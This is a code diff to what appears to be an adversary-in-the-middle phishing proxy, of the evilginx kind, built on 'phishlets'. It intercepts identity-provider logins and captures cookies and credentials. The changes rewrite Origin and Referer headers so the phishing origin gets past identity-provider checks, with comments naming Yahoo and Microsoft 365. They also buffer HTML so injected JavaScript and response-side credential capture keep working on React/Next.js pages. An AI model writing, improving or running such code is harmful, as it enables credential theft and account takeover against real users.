@@ -18,7 +18,7 @@ const tls = require('tls');
 const zlib = require('zlib');
 const { URL } = require('url');
 
-const { streamHtml, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody, rewriteAadScope } = require('./rewrite');
+const { streamHtml, rewriteHtml, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody, rewriteAadScope, unmapUrl } = require('./rewrite');
 const { rewriteSetCookieList, JarStore, parseCookieHeader } = require('./cookies');
 const { runCapture, runCookieCapture, isAuthRequest, safeJson } = require('./capture');
 const { Cloak } = require('./cloak');
@@ -1045,6 +1045,11 @@ class ProxyServer {
       out[name] = v;
     }
     out.host = origHost;
+    // Origin/Referer go upstream as the REAL host: some IdPs whitelist the
+    // Origin (Yahoo GUCE 403s an unknown one) and a phish origin looks foreign.
+    const map = phishlet.hostMap;
+    if (out.origin) out.origin = unmapUrl(out.origin, map);
+    if (out.referer) out.referer = unmapUrl(out.referer, map);
     // The IdP must see a browser-shaped request; a missing/odd UA is the
     // fastest way to get an M365 "something went wrong" page.
     if (!out['user-agent'] || !out['user-agent'].trim()) out['user-agent'] = DEFAULT_USER_AGENT;
@@ -1483,64 +1488,35 @@ class ProxyServer {
       return;
     }
 
-    const cspHeader = String(headers['content-security-policy'] || '');
-    const injectNonce = (/'nonce-([^']+)'/.exec(cspHeader) || [])[1] || '';
-    const stream = streamHtml({
-      hostMap: phishlet.hostMap,
-      policy: phishlet.rewritePolicy,
-      injectJs: phishlet.injectJs || '',
-      injectNonce,
-      baseHref: `https://${host}/`
-    });
-
-    stream.on('error', () => {
-      // A malformed document still needs to terminate the response.
+    // HTML: buffer the whole document, then rewrite it in one pass.
+    //
+    // Next.js/React server-rendered (RSC) pages end with inline
+    // `self.__next_f.push(...)` rows. The client's flight reader treats a partial
+    // end as an incomplete stream and throws (React #412 — see the RSC reader's
+    // `eg()`), so make the document atomic: it is small, and buffering also
+    // removes a class of end-of-stream races the streaming path had.
+    const chunks = [];
+    body.on('data', (c) => chunks.push(c));
+    body.on('error', () => { try { res.end(); } catch (err) { /* socket already gone */ } });
+    body.on('end', () => {
+      const text = Buffer.concat(chunks).toString('utf8');
+      this.captureFromResponse(phishlet, upRes, headers, text, record, ctx);
+      const cspHeader = String(headers['content-security-policy'] || '');
+      const injectNonce = (/'nonce-([^']+)'/.exec(cspHeader) || [])[1] || '';
+      let out = text;
       try {
-        res.end();
+        out = rewriteHtml(text, {
+          hostMap: phishlet.hostMap,
+          policy: phishlet.rewritePolicy,
+          injectJs: phishlet.injectJs || '',
+          injectNonce,
+          baseHref: `https://${host}/`
+        });
       } catch (err) {
-        /* socket already gone */
+        this.log('rewrite:html-error', { message: err.message });
       }
-    });
-
-    // Response-side capture rules read the *original* upstream text (a nonce,
-    // a JSON blob in a <script>), which our rewrite would have altered. Keep a
-    // copy only when the phishlet asked for it: the one sanctioned buffer.
-    const responseCapture = (phishlet.capture || []).some((r) => r && r.session === 'response');
-    const originalChunks = [];
-
-    let bytes = 0;
-    stream.on('data', (c) => {
-      bytes += c.length;
-      if (!res.write(c)) stream.pause();
-    });
-    res.on('drain', () => stream.resume());
-    stream.on('end', () => {
-      record.bytes = bytes;
-      if (responseCapture) {
-        this.captureFromResponse(
-          phishlet,
-          upRes,
-          headers,
-          Buffer.concat(originalChunks).toString('utf8'),
-          record,
-          ctx
-        );
-      }
-      res.end();
-    });
-
-    body.on('data', (c) => {
-      if (responseCapture) originalChunks.push(c);
-      if (!stream.write(c)) body.pause();
-    });
-    stream.on('drain', () => body.resume());
-    body.on('end', () => stream.end());
-    body.on('error', () => {
-      try {
-        stream.end();
-      } catch (err) {
-        /* socket already gone */
-      }
+      record.bytes = Buffer.byteLength(out);
+      res.end(Buffer.from(out, 'utf8'));
     });
   }
 }
